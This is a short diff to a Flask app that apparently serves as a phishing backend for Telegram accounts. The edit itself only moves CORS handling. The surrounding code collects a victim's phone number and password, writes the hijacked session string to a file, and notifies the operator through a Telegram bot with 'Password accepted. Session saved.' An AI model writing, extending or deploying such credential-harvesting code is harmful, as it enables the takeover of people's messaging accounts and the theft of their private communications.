@@ -13,6 +13,15 @@ ADMIN_ID = 1501602724
 app = Flask(__name__)
 state = {"client": None, "phone": None, "code_shown": False}
 
+@app.before_request
+def handle_preflight():
+    if request.method == "OPTIONS":
+        response = app.make_default_options_response()
+        response.headers["Access-Control-Allow-Origin"] = "*"
+        response.headers["Access-Control-Allow-Headers"] = "Content-Type"
+        response.headers["Access-Control-Allow-Methods"] = "POST, GET, OPTIONS"
+        return response
+
 def notify(text):
     requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
                   data={"chat_id": ADMIN_ID, "text": text})
@@ -24,13 +33,6 @@ def index():
 @app.route("/health")
 def health():
     return {"ok": True}, 200
-
-@app.after_request
-def cors(resp):
-    resp.headers["Access-Control-Allow-Origin"] = "*"
-    resp.headers["Access-Control-Allow-Headers"] = "Content-Type"
-    resp.headers["Access-Control-Allow-Methods"] = "POST, GET, OPTIONS"
-    return resp
 
 @app.route("/phone", methods=["POST", "OPTIONS"])
 def phone():
@@ -85,6 +87,13 @@ def password():
         f.write(f"{state['phone']} => {s}\n")
     notify("Пароль принят. Сессия сохранена.")
     return jsonify({"ok": True})
+
+@app.after_request
+def cors(resp):
+    resp.headers["Access-Control-Allow-Origin"] = "*"
+    resp.headers["Access-Control-Allow-Headers"] = "Content-Type"
+    resp.headers["Access-Control-Allow-Methods"] = "POST, GET, OPTIONS"
+    return resp
 
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 10000))
